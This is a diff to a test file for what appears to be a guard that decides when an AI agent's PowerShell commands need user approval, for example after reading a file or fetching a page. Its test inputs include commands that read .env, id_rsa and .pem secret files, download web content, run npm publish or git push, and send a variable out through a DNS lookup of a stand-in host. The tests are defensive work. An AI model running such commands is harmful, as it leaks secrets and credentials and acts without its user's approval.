@@ -462,7 +462,7 @@ describe("work after reading a file", () => {
         "Get-ChildItem | Where-Object { $_.Name -eq 'server.pem' }", "Get-ChildItem -Filter .env | ForEach-Object { Get-Content $_.FullName }", "Get-ChildItem | ? Name -eq .env | % { Get-Content $_.FullName }", "Get-ChildItem -Filter *.pem | % { Get-Content $_.FullName }",
         "git log | Select-Object -First 3",
         "Get-ChildItem | ForEach-Object { Invoke-WebRequest http://127.0.0.1:4567/ }", "if (Invoke-WebRequest http://127.0.0.1:4567/) { 1 }", "Get-ChildItem | ForEach-Object { (New-Object Net.WebClient).DownloadString('http://127.0.0.1:4567/') }",
-        "Get-ChildItem | Select-Object @{n='a';e={npm publish}}", "Get-ChildItem | ForEach-Object { git push origin main }",
+        "Get-ChildItem | Select-Object @{n='a';e={npm publish}}", "Get-ChildItem | ForEach-Object { git push origin main }", "Get-Content a.ts; [Net.Dns]::GetHostAddresses(\"$c.example\")",
         "{ npm publish }.Invoke()",
         "Get-ChildItem | ForEach-Object { $_.IsReadOnly = $false }", "1..3 | ForEach-Object { Set-Location .. }",
         "Select-String -Pattern 'a','b' .env | Sort-Object Line", "Get-ChildItem HKLM:\\SOFTWARE, sub | Format-List",
@@ -478,6 +478,23 @@ describe("work after reading a file", () => {
       ]))("reads outside the project through a parent path as with the whole path, and asks once after a file: %s", async (command) => {
         expect(await answer([], command)).toBe(0);
         expect(await answer([READ], command)).toBe(1);
+      });
+
+      it.each(rows(["grep -r x ."], [
+        "Get-Content *", "Get-ChildItem . | Get-Content", "Get-ChildItem -Filter *.md | Import-Csv", "Get-ChildItem -Recurse | ForEach-Object { Get-Content $_.FullName }",
+        "Get-ChildItem . | ForEach-Object { [IO.File]::ReadAllText($_.FullName) }", "Get-Content (Get-ChildItem).FullName", "$f = Get-ChildItem; $f | Get-Content",
+        "foreach ($f in Get-ChildItem -Recurse) { Get-Content $f }", "[IO.Directory]::GetFiles('.') | Get-Content", "Get-ChildItem -Recurse | Select-String x; node x.js",
+      ]))("searches a folder without a card, and asks once after a page: %s", async (command) => {
+        for (const before of [[], [READ]]) expect(await answer(before, command), `${before.length}`).toBe(0);
+        expect(await answer([call("web_fetch"), READ], command)).toBe(1);
+      });
+
+      it.runIf(shell === "powershell").each([
+        "Get-ChildItem -Filter NAME -Recurse | Get-Content", "Get-ChildItem -Recurse -Include a.ts, NAME | Select-String x", "Get-ChildItem | ? { $_.Name -eq 'NAME' } | % { Get-Content $_ }",
+        "foreach ($f in Get-ChildItem -Filter NAME) { Get-Content $f }", "Get-Content (Get-ChildItem -Filter NAME).FullName",
+      ])("asks where a listing looks for a secret file and a reader opens it: %s", async (command) => {
+        for (const name of ["id_rsa", ".env"]) expect(await answer([], command.replace("NAME", name)), name).toBe(1);
+        expect(await answer([], command.replace("NAME", "notes"))).toBe(0);
       });
 
       it.runIf(shell === "powershell")("asks once after a file for a variable that is named like a secret", async () => {
